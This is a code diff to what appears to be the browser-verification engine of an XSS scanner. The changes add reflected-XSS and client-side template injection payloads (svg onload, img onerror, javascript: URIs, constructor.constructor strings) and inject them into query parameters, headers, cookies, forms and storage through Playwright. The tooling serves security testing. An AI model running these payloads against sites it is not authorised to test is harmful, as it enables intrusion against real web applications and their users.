@@ -1,9 +1,31 @@
 from __future__ import annotations
 
+import re
 import secrets
-from urllib.parse import quote
+from urllib.parse import parse_qsl, quote, urlencode, urlsplit, urlunsplit
 
 from . import params
+
+_MARK_CALL_RE = re.compile(
+    r"\b(alert|confirm|prompt)\s*(\((?:[^()]|\([^()]*\))*\)|`[^`]*`)",
+    re.IGNORECASE)
+
+
+def _marker_variants(working, m):
+    out = []
+    seen = set()
+    repls = ["alert(/%s/.source)" % m, "alert('%s')" % m]
+    for p in working or []:
+        if not _MARK_CALL_RE.search(p):
+            continue
+        for repl in repls:
+            v = _MARK_CALL_RE.sub(repl, p)
+            if v not in seen:
+                seen.add(v)
+                out.append(v)
+        if len(out) >= 16:
+            break
+    return out
 
 
 def new_marker() -> str:
@@ -12,6 +34,7 @@ def new_marker() -> str:
 
 def _payloads_for(context: str, m: str) -> list[str]:
     a = "alert('%s')" % m
+    a2 = "alert(/%s/.source)" % m
     html = [
         '"><svg onload=%s>' % a,
         "'><svg onload=%s>" % a,
@@ -23,6 +46,9 @@ def _payloads_for(context: str, m: str) -> list[str]:
         '"><details open ontoggle=%s>' % a,
         '"><script>%s</script>' % a,
         "<script>%s</script>" % a,
+        '"><svg onload=%s>' % a2,
+        "<svg onload=%s>" % a2,
+        "<img src=x onerror=%s>" % a2,
     ]
     attribute = [
         '"><svg onload=%s>' % a,
@@ -32,6 +58,8 @@ def _payloads_for(context: str, m: str) -> list[str]:
         "'><svg onload=%s>" % a,
         "' onmouseover=%s x='" % a,
         "' autofocus onfocus=%s x='" % a,
+        '" onmouseover=%s x="' % a2,
+        '"><svg onload=%s>' % a2,
     ]
     attribute_unquoted = [
         " onmouseover=%s " % a,
@@ -50,10 +78,18 @@ def _payloads_for(context: str, m: str) -> list[str]:
         "javascript:%s" % a,
         "jAvAsCrIpt:%s" % a,
         '"><svg onload=%s>' % a,
+        "javascript:%s" % a2,
     ]
     comment = ["--><svg onload=%s>" % a, "--!><img src=x onerror=%s>" % a]
     rcdata = ["</textarea><svg onload=%s>" % a, "</title><img src=x onerror=%s>" % a]
     style = ["</style><svg onload=%s>" % a, "</style><script>%s</script>" % a]
+    csti = [
+        "{{constructor.constructor('%s')()}}" % a2,
+        "{{$on.constructor('%s')()}}" % a2,
+        "{{_openBlock.constructor('%s')()}}" % a2,
+        "${%s}" % a,
+        "#{%s}" % a,
+    ]
     table = {
         "html": html,
         "json_reflection": html,
@@ -64,7 +100,10 @@ def _payloads_for(context: str, m: str) -> list[str]:
         "comment": comment,
         "rcdata": rcdata,
         "style": style,
+        "csti": csti,
     }
+    if context and context not in table and "csti" in context.lower():
+        return csti
     return table.get(context, html)
 
 
@@ -168,7 +207,21 @@ _TRIGGER_JS = r"""
         if (a.length > 2 && a.slice(0,2).toLowerCase() === 'on') fire(el, a.slice(2));
       }
       try { if (typeof el.focus === 'function') el.focus(); } catch(e){}
-      try { if (typeof el.click === 'function') el.click(); } catch(e){}
+      try {
+        let navRisk = false;
+        const tn2 = (el.tagName || '').toLowerCase();
+        if (tn2 === 'a' || tn2 === 'area') {
+          const h = (el.getAttribute('href') || '').trim().toLowerCase();
+          navRisk = h !== '' && h.indexOf('javascript:') !== 0 && h.charAt(0) !== '#';
+        } else if (tn2 === 'button') {
+          const ty = (el.getAttribute('type') || '').toLowerCase();
+          navRisk = ty !== 'button';
+        } else if (tn2 === 'input') {
+          const ty = (el.getAttribute('type') || '').toLowerCase();
+          navRisk = (ty === 'submit' || ty === 'image' || ty === 'reset');
+        }
+        if (!navRisk && typeof el.click === 'function') el.click();
+      } catch(e){}
       try {
         const tn = (el.tagName || '').toLowerCase();
         if ((tn === 'animate' || tn === 'set' || tn === 'animatetransform')
@@ -205,6 +258,12 @@ _FORM_POST_JS = (
     "const i=document.createElement('input');i.name=n;i.value=v;f.appendChild(i);"
     "document.body.appendChild(f);f.submit();}")
 
+_FORM_POST_MULTI_JS = (
+    "([a,pairs])=>{const f=document.createElement('form');f.method='POST';f.action=a;"
+    "for(const [n,v] of pairs){const i=document.createElement('input');"
+    "i.name=n;i.value=v;f.appendChild(i);}"
+    "document.body.appendChild(f);f.submit();}")
+
 _FETCH_WRITE_JS = (
     "async ([u,b,ct])=>{try{const r=await fetch(u,{method:'POST',"
     "headers:{'Content-Type':ct},body:b});const t=await r.text();"
@@ -234,11 +293,13 @@ def _mk_handler(msgs):
 
 class Engine:
 
-    def __init__(self, timeout=8.0, headless=True, capture=False, storage_state=None):
+    def __init__(self, timeout=8.0, headless=True, capture=False, storage_state=None,
+                 auth_headers=None):
         self.timeout = timeout
         self.headless = headless
         self.capture = capture
         self.storage_state = storage_state
+        self.auth_headers = auth_headers or {}
         self._shot = None
         self._pw = None
         self.browser = None
@@ -261,6 +322,11 @@ class Engine:
             self.ctx = self.browser.new_context(ignore_https_errors=True)
         self.ctx.set_default_navigation_timeout(int(self.timeout * 1000))
         self.ctx.set_default_timeout(int(self.timeout * 1000))
+        if self.auth_headers:
+            try:
+                self.ctx.set_extra_http_headers(dict(self.auth_headers))
+            except Exception:
+                pass
         self.ctx.add_init_script(_INIT_SCRIPT)
         return self
 
@@ -277,9 +343,18 @@ class Engine:
         msgs: list[str] = []
         self._shot = None
         page.on("dialog", _mk_handler(msgs))
+        def _drain():
+            try:
+                prog = page.evaluate("window.__xd || []")
+                for d in prog:
+                    msgs.append(d.get("message", ""))
+            except Exception:
+                pass
+
         try:
             nav(page)
             page.wait_for_timeout(300)
+            _drain()
             if hashnav:
                 try:
                     page.evaluate(_HASH_JS)
@@ -292,12 +367,7 @@ class Engine:
                     except Exception:
                         pass
                 page.wait_for_timeout(200)
-            try:
-                prog = page.evaluate("window.__xd || []")
-                for d in prog:
-                    msgs.append(d.get("message", ""))
-            except Exception:
-                pass
+            _drain()
             if self.capture and msgs:
                 try:
                     import base64
@@ -315,7 +385,7 @@ class Engine:
 
     @staticmethod
     def _fired(msgs, marker) -> bool:
-        return any(marker in (x or "") for x in msgs)
+        return any((x or "").strip() == marker for x in msgs)
 
     def _inject(self, f, payload) -> list[str]:
         method = (f.get("method") or "GET").upper()
@@ -339,21 +409,25 @@ class Engine:
 
         if method == "HEADER":
             try:
-                self.ctx.set_extra_http_headers({name: payload})
+                self.ctx.set_extra_http_headers({**self.auth_headers, name: payload})
             except Exception:
                 return []
             try:
                 return self._run(lambda p: p.goto(url, wait_until="domcontentloaded"))
             finally:
                 try:
-                    self.ctx.set_extra_http_headers({})
+                    self.ctx.set_extra_http_headers(dict(self.auth_headers))
                 except Exception:
                     pass
 
         if method == "COOKIE":
+            cname = name.split(":", 1)[1] if ":" in name else "xpars"
             try:
-                self.ctx.clear_cookies()
-                self.ctx.add_cookies([{"name": "xpars", "value": payload, "url": url}])
+                saved = self.ctx.cookies()
+            except Exception:
+                saved = None
+            try:
+                self.ctx.add_cookies([{"name": cname, "value": payload, "url": url}])
             except Exception:
                 return []
             try:
@@ -361,10 +435,25 @@ class Engine:
             finally:
                 try:
                     self.ctx.clear_cookies()
+                    if saved:
+                        self.ctx.add_cookies(saved)
                 except Exception:
                     pass
 
         if method == "POST":
+            fields = f.get("form_fields")
+            if fields:
+                fvals = f.get("form_values") or {}
+                pairs = [[n, (payload if n == name else fvals.get(n, "1"))]
+                         for n in fields]
+                if name not in fields:
+                    pairs.append([name, payload])
+
+                def nav(p):
+                    p.goto("about:blank")
+                    p.evaluate(_FORM_POST_MULTI_JS, [url, pairs])
+                return self._run(nav)
+
             def nav(p):
                 p.goto("about:blank")
                 p.evaluate(_FORM_POST_JS, [url, name, payload])
@@ -378,7 +467,16 @@ class Engine:
             if tpl is not None and jp is not None:
                 body = _json.dumps(jsontpl.set_at(tpl, tuple(jp), payload))
             else:
-                body = _json.dumps({name: payload})
+                fields = f.get("form_fields")
+                if fields:
+                    fvals = f.get("form_values") or {}
+                    d = {n: (payload if n == name else fvals.get(n, "1"))
+                         for n in fields}
+                    if name not in d:
+                        d[name] = payload
+                    body = _json.dumps(d)
+                else:
+                    body = _json.dumps({name: payload})
 
             def nav(p):
                 p.goto(url.split("#")[0], wait_until="domcontentloaded")
@@ -411,7 +509,13 @@ class Engine:
     def confirm_finding(self, f) -> bool:
         m = new_marker()
         contexts = f.get("contexts") or ([f.get("context")] if f.get("context") else [])
-        for payload in _finding_candidates(contexts, m):
+        cands = _marker_variants(f.get("working_payloads"), m)
+        seen = set(cands)
+        for p in _finding_candidates(contexts, m):
+            if p not in seen:
+                seen.add(p)
+                cands.append(p)
+        for payload in cands:
             if self._fired(self._inject(f, payload), m):
                 f["verified"] = True
                 f["how"] = "browser-execution"
@@ -431,9 +535,21 @@ class Engine:
                                               wait_until="domcontentloaded"),
                              hashnav=True)
         if kind == "search":
-            sep = "&" if "?" in base else "?"
-            return self._run(lambda p: p.goto(base + sep + "xpars=" + quote(payload, safe=""),
-                                              wait_until="domcontentloaded"))
+            names = {"xpars", "q", "s", "search", "query", "redirect", "url", "next",
+                     "r", "lang", "keyword", "term", "id", "name", "p", "ref",
+                     "return", "returnurl", "callback", "view", "page"}
+            parts = urlsplit(base)
+            merged = {}
+            try:
+                for k, _ in parse_qsl(parts.query, keep_blank_values=True):
+                    merged[k] = payload
+            except Exception:
+                pass
+            for n in names:
+                merged[n] = payload
+            qs = urlencode(merged, quote_via=quote)
+            target = urlunsplit((parts.scheme, parts.netloc, parts.path, qs, ""))
+            return self._run(lambda p: p.goto(target, wait_until="domcontentloaded"))
         if kind == "name":
             def nav(p):
                 p.goto("about:blank")
@@ -450,7 +566,10 @@ class Engine:
             return self._run(nav)
         if kind == "cookie":
             try:
-                self.ctx.clear_cookies()
+                saved = self.ctx.cookies()
+            except Exception:
+                saved = None
+            try:
                 self.ctx.add_cookies([{"name": k, "value": payload, "url": base}
                                       for k in COMMON_STORE_KEYS])
             except Exception:
@@ -460,15 +579,30 @@ class Engine:
             finally:
                 try:
                     self.ctx.clear_cookies()
+                    if saved:
+                        self.ctx.add_cookies(saved)
                 except Exception:
                     pass
         if kind == "storage":
             def nav(p):
                 p.goto(base, wait_until="domcontentloaded")
-                p.evaluate("([ks,v])=>{try{for(const k of ks){"
-                           "localStorage.setItem(k,v);sessionStorage.setItem(k,v);}}"
-                           "catch(e){}}", [list(COMMON_STORE_KEYS), payload])
+                try:
+                    saved = p.evaluate("(ks)=>{const o={};for(const k of ks){"
+                                       "o[k]=[localStorage.getItem(k),"
+                                       "sessionStorage.getItem(k)];}return o;}",
+                                       list(COMMON_STORE_KEYS))
+                except Exception:
+                    saved = {}
+                p.evaluate("([ks,v])=>{for(const k of ks){try{"
+                           "localStorage.setItem(k,v);sessionStorage.setItem(k,v);}"
+                           "catch(e){}}}", [list(COMMON_STORE_KEYS), payload])
                 p.goto(base, wait_until="domcontentloaded")
+                if saved:
+                    p.evaluate("(s)=>{for(const k in s){try{const o=s[k];"
+                               "if(o[0]===null)localStorage.removeItem(k);"
+                               "else localStorage.setItem(k,o[0]);"
+                               "if(o[1]===null)sessionStorage.removeItem(k);"
+                               "else sessionStorage.setItem(k,o[1]);}catch(e){}}}", saved)
             return self._run(nav)
         return []
 
@@ -501,7 +635,7 @@ VERIFY_METHODS = ("GET", "CSTI-GET", "PATH", "POST", "POST-JSON", "GRAPHQL",
 
 
 def run(findings, dom=None, timeout=8.0, headless=True, capture=False,
-        storage_state=None) -> dict:
+        storage_state=None, auth_headers=None) -> dict:
     dom = dom or []
     f_targets = [f for f in findings if (f.get("method") or "GET").upper() in VERIFY_METHODS]
     d_targets = [d for d in dom if _dom_kinds(d.get("sources", []))]
@@ -513,7 +647,7 @@ def run(findings, dom=None, timeout=8.0, headless=True, capture=False,
     if not summary["supported"] or (not f_targets and not d_targets):
         return summary
     with Engine(timeout=timeout, headless=headless, capture=capture,
-                storage_state=storage_state) as eng:
+                storage_state=storage_state, auth_headers=auth_headers) as eng:
         for f in f_targets:
             try:
                 if eng.confirm_finding(f):
